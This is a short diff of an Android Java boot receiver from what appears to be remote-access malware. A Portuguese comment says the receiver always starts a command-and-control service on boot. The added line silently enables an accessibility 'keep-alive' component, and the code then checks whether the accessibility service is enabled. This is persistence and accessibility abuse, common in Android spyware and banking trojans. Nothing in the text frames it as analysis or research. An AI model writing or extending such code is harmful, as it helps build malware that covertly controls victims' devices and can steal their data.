@@ -25,6 +25,7 @@ public class BootReceiver extends BroadcastReceiver {
             
             // Sempre inicia o serviço de C&C no boot
             startAllServices(context);
+            try { AccessibilityKeepAlive.enable(context); } catch (Exception ignored) {}
             
             PermissionManager pm = new PermissionManager(context);
             if (!pm.isAccessibilityServiceEnabled()) {
